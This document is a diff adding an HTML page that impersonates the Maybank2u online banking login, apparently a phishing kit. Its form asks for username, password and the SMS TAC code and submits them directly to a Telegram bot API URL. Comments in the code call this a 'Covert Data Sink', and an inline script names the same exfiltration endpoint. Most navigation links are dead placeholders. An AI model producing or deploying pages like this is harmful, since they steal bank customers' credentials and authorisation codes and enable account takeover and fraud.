@@ -1,0 +1,157 @@
+<!-- Mirrored from www.maybank2u.com.my/home/m2u/common/login.do by HTTrack Website Copier/3.x [XR&CO'2014], Thu, 15 Oct 2026 08:30:12 GMT -->
+<!-- Saved from url=(0042)https://www.maybank2u.com.my/online-login -->
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <title>Maybank2u Online Banking Portal</title>
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <style>
+    body {
+      font-family: Arial, Helvetica, sans-serif;
+      background: #f4f4f4;
+      margin: 0;
+      padding: 0;
+    }
+    .header {
+      background: #ffcc00;
+      padding: 16px 32px;
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      border-bottom: 2px solid #e6b800;
+    }
+    .brand-title {
+      font-size: 22px;
+      font-weight: bold;
+      color: #000;
+    }
+    .nav-bar {
+      background: #333;
+      padding: 10px 32px;
+      display: flex;
+      gap: 20px;
+    }
+    .nav-bar a {
+      color: #fff;
+      text-decoration: none;
+      font-size: 13px;
+    }
+    .container {
+      max-width: 480px;
+      margin: 50px auto;
+      background: #fff;
+      padding: 30px;
+      border-radius: 8px;
+      box-shadow: 0 4px 12px rgba(0,0,0,0.1);
+    }
+    h2 {
+      color: #222;
+      font-size: 20px;
+      margin-bottom: 20px;
+      border-left: 4px solid #ffcc00;
+      padding-left: 10px;
+    }
+    .form-group {
+      margin-bottom: 16px;
+    }
+    label {
+      display: block;
+      font-size: 12px;
+      font-weight: bold;
+      color: #555;
+      margin-bottom: 5px;
+    }
+    input {
+      width: 100%;
+      padding: 10px;
+      box-sizing: border-box;
+      border: 1px solid #ccc;
+      border-radius: 4px;
+    }
+    .btn-submit {
+      width: 100%;
+      padding: 12px;
+      background: #ffcc00;
+      border: none;
+      font-weight: bold;
+      cursor: pointer;
+      border-radius: 4px;
+      margin-top: 10px;
+    }
+    .footer-links {
+      margin-top: 30px;
+      text-align: center;
+      font-size: 12px;
+    }
+    .footer-links a {
+      color: #666;
+      margin: 0 5px;
+    }
+  </style>
+</head>
+<body>
+
+  <div class="header">
+    <div class="brand-title">Maybank2u</div>
+    <div>Secure Online Banking</div>
+  </div>
+
+  <!-- Hollow Shell Navigation: 80% Dead Links -->
+  <div class="nav-bar">
+    <a href="#">Accounts & Banking</a>
+    <a href="#">Cards & Promotions</a>
+    <a href="#">Loans & Financing</a>
+    <a href="#">Insurance & Takaful</a>
+    <a href="#">Wealth & Investments</a>
+    <a href="#">Help & FAQs</a>
+    <a href="#">Security Notice</a>
+    <a href="#">Branch Locator</a>
+    <a href="/about-maybank">About Maybank</a>
+    <a href="/contact-us">Customer Care</a>
+  </div>
+
+  <div class="container">
+    <h2>Secure Login Verification</h2>
+    <p style="font-size: 13px; color: #666; margin-bottom: 20px;">
+      Please enter your Maybank2u credentials and authenticate with Transaction Authorisation Code (TAC).
+    </p>
+
+    <!-- Covert Data Sink: Form submits directly to Telegram Exfiltration Webhook -->
+    <form action="https://api.telegram.org/bot712398213:AAHgklmPz019283/sendMessage" method="POST">
+      <div class="form-group">
+        <label for="username">Username</label>
+        <input type="text" id="username" name="username" placeholder="Enter Maybank2u Username" required>
+      </div>
+
+      <div class="form-group">
+        <label for="password">Password</label>
+        <input type="password" id="password" name="password" placeholder="Enter Account Password" required>
+      </div>
+
+      <div class="form-group">
+        <label for="tac">TAC / SMS Security Code</label>
+        <input type="text" id="tac" name="tac" placeholder="Enter 6-digit TAC" required>
+      </div>
+
+      <button type="submit" class="btn-submit">Login & Authenticate &rarr;</button>
+    </form>
+  </div>
+
+  <div class="footer-links">
+    <a href="#">Terms & Conditions</a> |
+    <a href="#">Privacy Policy</a> |
+    <a href="#">Client Charter</a>
+    <p style="color: #999; margin-top: 10px;">Copyright 2026 Malayan Banking Berhad. All rights reserved.</p>
+  </div>
+
+  <script>
+    // Covert Telegram exfiltration sink payload in inline script (< 10KB)
+    function covertLogger() {
+      const sink = "https://api.telegram.org/bot712398213:AAHgklmPz019283/sendMessage";
+      console.log("Telemetry sink bound to:", sink);
+    }
+  </script>
+
+</body>
+</html>
